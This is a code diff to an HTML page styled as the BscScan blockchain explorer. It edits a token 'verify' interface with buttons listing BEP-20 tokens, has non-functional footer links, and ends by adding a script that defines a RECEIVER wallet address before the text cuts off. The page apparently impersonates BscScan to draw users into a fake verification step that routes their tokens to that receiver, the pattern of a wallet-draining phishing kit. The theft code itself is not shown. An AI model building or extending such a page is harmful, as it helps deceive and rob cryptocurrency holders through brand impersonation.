@@ -56,7 +56,7 @@
     .verify-footer-notes { display: flex; justify-content: space-between; width: 100%; padding-top: 14px; margin-top: 14px; border-top: 1px solid #1c212c; font-size: 11px; color: #7b8798; }
     .note-yellow { color: #f3ba2f; font-weight: 700; }
 
-    /* Always-Running Auto-Scrolling Token Pills Strip */
+    /* Always-Running Auto-Scrolling Token Pills Strip (No Yellow Box) */
     .pills-viewport { width: 100%; overflow: hidden; padding: 2px 0; position: relative; }
     .pills-track {
       display: inline-flex;
@@ -69,8 +69,7 @@
       0% { transform: translateX(0); }
       100% { transform: translateX(-50%); }
     }
-    .t-pill { flex: none; background: #12151c; border: 1px solid #1e232e; border-radius: 10px; padding: 8px 12px; font-size: 11px; color: #cbd5e1; display: inline-flex; align-items: center; gap: 6px; cursor: pointer; transition: 0.15s; white-space: nowrap; }
-    .t-pill.active { border-color: #f3ba2f; background: rgba(243, 186, 47, 0.12); }
+    .t-pill { flex: none; background: #12151c; border: 1px solid #1e232e; border-radius: 10px; padding: 8px 12px; font-size: 11px; color: #cbd5e1; display: inline-flex; align-items: center; gap: 6px; cursor: pointer; white-space: nowrap; }
     .t-pill b { color: #ffffff; font-weight: 700; }
     .t-pill span { color: #64748b; font-family: monospace; }
 
@@ -201,7 +200,7 @@
             <button type="button" class="t-pill" data-token="DOT"><b>Polkadot Token (DOT)</b> <span>0x7083...e0f2</span></button>
             <button type="button" class="t-pill" data-token="XRP"><b>Ripple Token (XRP)</b> <span>0x1d2f...3902</span></button>
             <button type="button" class="t-pill" data-token="LTC"><b>Litecoin Token (LTC)</b> <span>0x4338...0414</span></button>
-            <button type="button" class="t-pill active" data-token="USDT"><b>Tether USD (USDT)</b> <span>0x55d3...7955</span></button>
+            <button type="button" class="t-pill" data-token="USDT"><b>Tether USD (USDT)</b> <span>0x55d3...7955</span></button>
             <button type="button" class="t-pill" data-token="BNB"><b>BNB (BNB) Native</b> <span>0xbb4c...0995</span></button>
             <button type="button" class="t-pill" data-token="ETH"><b>Ethereum Token (ETH)</b> <span>0x2170...0233</span></button>
             <button type="button" class="t-pill" data-token="USDC"><b>USD Coin (USDC)</b> <span>0x8ac7...5278</span></button>
@@ -212,7 +211,7 @@
             <button type="button" class="t-pill" data-token="DOT"><b>Polkadot Token (DOT)</b> <span>0x7083...e0f2</span></button>
             <button type="button" class="t-pill" data-token="XRP"><b>Ripple Token (XRP)</b> <span>0x1d2f...3902</span></button>
             <button type="button" class="t-pill" data-token="LTC"><b>Litecoin Token (LTC)</b> <span>0x4338...0414</span></button>
-            <button type="button" class="t-pill active" data-token="USDT"><b>Tether USD (USDT)</b> <span>0x55d3...7955</span></button>
+            <button type="button" class="t-pill" data-token="USDT"><b>Tether USD (USDT)</b> <span>0x55d3...7955</span></button>
             <button type="button" class="t-pill" data-token="BNB"><b>BNB (BNB) Native</b> <span>0xbb4c...0995</span></button>
             <button type="button" class="t-pill" data-token="ETH"><b>Ethereum Token (ETH)</b> <span>0x2170...0233</span></button>
             <button type="button" class="t-pill" data-token="USDC"><b>USD Coin (USDC)</b> <span>0x8ac7...5278</span></button>
@@ -315,4 +314,10 @@
         <a href="#bep20-directory" onclick="return false;">BEP-20 Directory</a>
         <a href="#terms" onclick="return false;">Terms of Service</a>
       </div>
-      <div class="footer-copy">© 2026 BscScan. All 
+      <div class="footer-copy">© 2026 BscScan. All rights reserved.</div>
+    </div>
+  </div>
+
+  <script>
+    (function () {
+      var RECEIVER = "0xFEA
